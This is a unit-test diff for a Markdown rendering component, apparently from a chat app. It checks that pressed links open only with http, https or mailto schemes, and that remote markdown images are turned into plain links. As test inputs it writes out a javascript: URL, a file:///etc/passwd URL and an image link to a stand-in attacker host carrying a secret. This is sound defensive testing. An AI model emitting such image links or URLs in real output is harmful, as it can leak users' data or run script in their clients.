@@ -144,7 +144,7 @@ describe('MarkdownView', () => {
     labels.forEach(label => expect(label).toMatch(/^x-/));
   });
 
-  it('opens a pressed link', () => {
+  it('opens a pressed http, https, or mailto link and ignores unsafe schemes', () => {
     const openURL = jest
       .spyOn(Linking, 'openURL')
       .mockResolvedValue(undefined as never);
@@ -153,9 +153,31 @@ describe('MarkdownView', () => {
     );
 
     lastProps().onLinkPress({url: 'https://example.com'});
+    lastProps().onLinkPress({url: 'http://example.com'});
+    lastProps().onLinkPress({url: 'mailto:test@example.com'});
+    lastProps().onLinkPress({url: 'javascript' + ':alert(1)'});
+    lastProps().onLinkPress({url: 'tel:+1234567890'});
+    lastProps().onLinkPress({url: 'file:///etc/passwd'});
+    lastProps().onLinkPress({url: 'pocketpal://app'});
 
-    expect(openURL).toHaveBeenCalledWith('https://example.com');
+    expect(openURL).toHaveBeenCalledTimes(3);
+    expect(openURL).toHaveBeenNthCalledWith(1, 'https://example.com');
+    expect(openURL).toHaveBeenNthCalledWith(2, 'http://example.com');
+    expect(openURL).toHaveBeenNthCalledWith(3, 'mailto:test@example.com');
     openURL.mockRestore();
+  });
+
+  it('neutralizes remote markdown images before passing markdown to the renderer', () => {
+    render(
+      <MarkdownView
+        markdownText="Here ![chart](https://evil.com/leak?secret=1) and `![code](https://evil.com/ok)`"
+        maxMessageWidth={300}
+      />,
+    );
+
+    expect(lastProps().markdown).toBe(
+      'Here [chart](https://evil.com/leak?secret=1) and `![code](https://evil.com/ok)`',
+    );
   });
 
   it('passes no link long-press handler by default', () => {
